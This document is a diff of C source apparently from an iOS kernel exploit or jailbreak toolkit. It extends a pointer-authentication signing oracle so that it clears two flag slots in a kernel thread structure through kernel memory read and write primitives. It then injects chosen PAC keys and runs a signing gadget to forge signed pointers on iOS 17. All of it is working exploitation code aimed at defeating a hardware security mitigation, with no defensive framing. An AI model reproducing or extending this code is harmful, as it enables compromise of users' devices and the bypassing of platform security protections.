@@ -127,6 +127,8 @@ static int g_pacKeyCacheNext = 0;
 static bool g_pacOracleReady = false;
 static uint32_t g_pacOracleClearFlagOff = 0;
 static uint32_t g_pacOracleClearMask = 0x1U;
+static uint32_t g_pacOracleClearFlagOff2 = 0;
+static uint32_t g_pacOracleClearMask2 = 0;
 static char g_pacLastProbeDiag[128] = "";
 
 const char *pac_last_probe_diag(void)
@@ -149,13 +151,55 @@ bool pac_remote_oracle_ready(void)
     return pac_is_local_active() || g_pacOracleReady;
 }
 
-static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint32_t clearMask, uint64_t keyA, uint64_t keyB, uint64_t *outSigned)
+static bool pac_slot_aliases_known_field(uint32_t flagOff)
+{
+    return (flagOff == off_thread_machine_contextdata ||
+            flagOff == off_thread_machine_upcb ||
+            flagOff == off_thread_machine_kstackptr ||
+            flagOff == off_thread_machine_rop_pid ||
+            flagOff == off_thread_machine_jop_pid ||
+            flagOff == off_thread_options);
+}
+
+static bool pac_clear_slot_mask(uint64_t threadAddr, uint32_t flagOff, uint32_t clearMask, const char *diagLabel)
+{
+    if (flagOff == 0 || clearMask == 0) {
+        return true;
+    }
+    uint64_t alignedQ = kread64(threadAddr + (flagOff & ~7ULL));
+    if (is_kaddr_valid(alignedQ)) {
+        if (diagLabel) {
+            snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:kaddr", diagLabel);
+        }
+        return false;
+    }
+    uint32_t pf = kread32(threadAddr + flagOff);
+    if ((pf & clearMask) == 0) {
+        if (diagLabel) {
+            snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:m0=0x%x", diagLabel, pf);
+        }
+        return false;
+    }
+    kwrite32(threadAddr + flagOff, pf & ~clearMask);
+    return true;
+}
+
+static bool pac_run_oracle_with_keys(uint32_t clearFlagOff1, uint32_t clearMask1,
+                                     uint32_t clearFlagOff2, uint32_t clearMask2,
+                                     uint64_t keyA, uint64_t keyB, uint64_t *outSigned)
 {
     if (outSigned) *outSigned = 0;
+    char slotTag[36];
+    if (clearFlagOff2 != 0 && clearMask2 != 0) {
+        snprintf(slotTag, sizeof(slotTag), "0x%x+%x", clearFlagOff1, clearFlagOff2);
+    } else {
+        snprintf(slotTag, sizeof(slotTag), "0x%x/%x", clearFlagOff1, clearMask1);
+    }
+
     if (!g_RC_gadgetPacia) {
         g_RC_gadgetPacia = find_pacia_gadget();
         if (!g_RC_gadgetPacia) {
-            snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:nogadget", clearFlagOff);
+            snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:nogadget", slotTag);
             return false;
         }
     }
@@ -163,14 +207,14 @@ static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint32_t clearMask, 
     mach_port_t pacThread = MACH_PORT_NULL;
     kern_return_t kr = thread_create(mach_task_self_, &pacThread);
     if (kr != KERN_SUCCESS || !MACH_PORT_VALID(pacThread)) {
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:tc=0x%x", clearFlagOff, kr);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:tc=0x%x", slotTag, kr);
         return false;
     }
 
     void *stack = malloc(0x4000);
     if (!stack) {
         pac_cleanup(pacThread, MACH_PORT_NULL, NULL);
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:nomem", clearFlagOff);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:nomem", slotTag);
         return false;
     }
     memset(stack, 0, 0x4000);
@@ -194,7 +238,7 @@ static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint32_t clearMask, 
         thread_set_exception_ports(pacThread, EXC_MASK_BAD_ACCESS, exceptionPort,
                                      EXCEPTION_STATE | MACH_EXCEPTION_CODES,
                                      ARM_THREAD_STATE64) != KERN_SUCCESS) {
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:excp", clearFlagOff);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:excp", slotTag);
         pac_cleanup(pacThread, exceptionPort, stack);
         return false;
     }
@@ -202,32 +246,22 @@ static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint32_t clearMask, 
     uint64_t pacThreadAddr = task_get_ipc_port_kobject(task_self(), pacThread);
     if (!is_kaddr_valid(pacThreadAddr) ||
         !thread_set_state_wrapper(pacThread, pacThreadAddr, &state)) {
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:setst", clearFlagOff);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:setst", slotTag);
         pac_cleanup(pacThread, exceptionPort, stack);
         return false;
     }
 
-    if (clearFlagOff != 0 && clearMask != 0) {
-        uint64_t alignedQ = kread64(pacThreadAddr + (clearFlagOff & ~7ULL));
-        if (is_kaddr_valid(alignedQ)) {
-            snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:kaddr", clearFlagOff);
-            pac_cleanup(pacThread, exceptionPort, stack);
-            return false;
-        }
-        uint32_t pf = kread32(pacThreadAddr + clearFlagOff);
-        if ((pf & clearMask) == 0) {
-            snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:m0=0x%x", clearFlagOff, pf);
-            pac_cleanup(pacThread, exceptionPort, stack);
-            return false;
-        }
-        kwrite32(pacThreadAddr + clearFlagOff, pf & ~clearMask);
+    if (!pac_clear_slot_mask(pacThreadAddr, clearFlagOff1, clearMask1, slotTag) ||
+        !pac_clear_slot_mask(pacThreadAddr, clearFlagOff2, clearMask2, slotTag)) {
+        pac_cleanup(pacThread, exceptionPort, stack);
+        return false;
     }
 
     thread_set_pac_keys(pacThreadAddr, keyA, keyB);
 
     kr = thread_resume(pacThread);
     if (kr != KERN_SUCCESS) {
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:rsm=0x%x", clearFlagOff, kr);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:rsm=0x%x", slotTag, kr);
         pac_cleanup(pacThread, exceptionPort, stack);
         return false;
     }
@@ -236,22 +270,25 @@ static bool pac_run_oracle_with_keys(uint32_t clearFlagOff, uint32_t clearMask, 
     memset(&exc, 0, sizeof(exc));
     bool got = wait_exception(exceptionPort, &exc, 120, false);
     uint64_t x16 = got ? exc.threadState.__x[16] : 0;
+    uint64_t excPC = got ? native_strip(exc.threadState.__pc) : 0;
+    uint64_t excCode2 = got ? exc.codeSecond : 0;
     pac_cleanup(pacThread, exceptionPort, stack);
 
     if (!got) {
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:wait", clearFlagOff);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:wait", slotTag);
         return false;
     }
     if (outSigned) *outSigned = x16;
     bool signedOk = (x16 != 0 && x16 != testPtr && native_strip(x16) == testPtr);
     if (!signedOk) {
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:nosig=0x%llx",
-                 clearFlagOff, (unsigned long long)x16);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "%s:nosig=%llx@%llx/%llx",
+                 slotTag, (unsigned long long)x16,
+                 (unsigned long long)excPC, (unsigned long long)excCode2);
     }
     return signedOk;
 }
 
-bool pac_probe_ios17_slot_with_mask(uint32_t flagOff, uint32_t clearMask)
+bool pac_probe_ios17_slot_pair(uint32_t flagOff1, uint32_t clearMask1, uint32_t flagOff2, uint32_t clearMask2)
 {
     g_pacLastProbeDiag[0] = '\0';
     if (!gIsPACSupported || terminus_is_active()) {
@@ -261,20 +298,23 @@ bool pac_probe_ios17_slot_with_mask(uint32_t flagOff, uint32_t clearMask)
         g_pacOracleReady = true;
         g_pacOracleClearFlagOff = 0;
         g_pacOracleClearMask = 0;
+        g_pacOracleClearFlagOff2 = 0;
+        g_pacOracleClearMask2 = 0;
         return true;
     }
-    if (flagOff < 0x40U || clearMask == 0 ||
+    if (flagOff1 < 0x40U || clearMask1 == 0 ||
         off_thread_machine_rop_pid == 0 || off_thread_machine_rop_pid == 0xdeaddead ||
         off_thread_machine_jop_pid == 0 || off_thread_machine_jop_pid == 0xdeaddead) {
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:nopid", flagOff);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "0x%x:nopid", flagOff1);
         return false;
     }
-    if (flagOff == off_thread_machine_contextdata ||
-        flagOff == off_thread_machine_upcb ||
-        flagOff == off_thread_machine_kstackptr ||
-        flagOff == off_thread_machine_rop_pid ||
-        flagOff == off_thread_machine_jop_pid ||
-        flagOff == off_thread_options) {
+    if (flagOff2 == flagOff1 && clearMask2 != 0) {
+        clearMask1 |= clearMask2;
+        flagOff2 = 0;
+        clearMask2 = 0;
+    }
+    if (pac_slot_aliases_known_field(flagOff1) ||
+        (flagOff2 != 0 && (flagOff2 < 0x40U || clearMask2 == 0 || pac_slot_aliases_known_field(flagOff2)))) {
         return false;
     }
 
@@ -283,18 +323,25 @@ bool pac_probe_ios17_slot_with_mask(uint32_t flagOff, uint32_t clearMask)
     const uint64_t kA2 = kA1 ^ 0x1000000000000001ULL;
     const uint64_t kB1 = 0x2233445566778899ULL;
     const uint64_t kB2 = kB1 ^ 0x1000000000000001ULL;
-    if (pac_run_oracle_with_keys(flagOff, clearMask, kA1, kB1, &sig1) &&
-        pac_run_oracle_with_keys(flagOff, clearMask, kA2, kB2, &sig2)) {
+    if (pac_run_oracle_with_keys(flagOff1, clearMask1, flagOff2, clearMask2, kA1, kB1, &sig1) &&
+        pac_run_oracle_with_keys(flagOff1, clearMask1, flagOff2, clearMask2, kA2, kB2, &sig2)) {
         if (sig1 != sig2) {
-            g_pacOracleClearFlagOff = flagOff;
-            g_pacOracleClearMask = clearMask;
+            g_pacOracleClearFlagOff = flagOff1;
+            g_pacOracleClearMask = clearMask1;
+            g_pacOracleClearFlagOff2 = flagOff2;
+            g_pacOracleClearMask2 = clearMask2;
             g_pacOracleReady = true;
             return true;
         }
-        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "off=0x%x:eq=0x%llx",
-                 flagOff, (unsigned long long)sig1);
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "0x%x:eq=0x%llx",
+                 flagOff1, (unsigned long long)sig1);
     }
     return false;
+}
+
+bool pac_probe_ios17_slot_with_mask(uint32_t flagOff, uint32_t clearMask)
+{
+    return pac_probe_ios17_slot_pair(flagOff, clearMask, 0, 0);
 }
 
 void pac_invalidate_thread_keys(void)
@@ -434,11 +481,9 @@ uint64_t remote_pac(uint64_t remoteThreadAddr, uint64_t address, uint64_t modifi
         return 0;
     }
 
-    if (g_pacOracleReady && g_pacOracleClearFlagOff != 0 && g_pacOracleClearMask != 0) {
-        uint32_t pf = kread32(pacThreadAddr + g_pacOracleClearFlagOff);
-        if (pf & g_pacOracleClearMask) {
-            kwrite32(pacThreadAddr + g_pacOracleClearFlagOff, pf & ~g_pacOracleClearMask);
-        }
+    if (g_pacOracleReady) {
+        pac_clear_slot_mask(pacThreadAddr, g_pacOracleClearFlagOff, g_pacOracleClearMask, NULL);
+        pac_clear_slot_mask(pacThreadAddr, g_pacOracleClearFlagOff2, g_pacOracleClearMask2, NULL);
     }
 
     thread_set_pac_keys(pacThreadAddr, keyA, keyB);
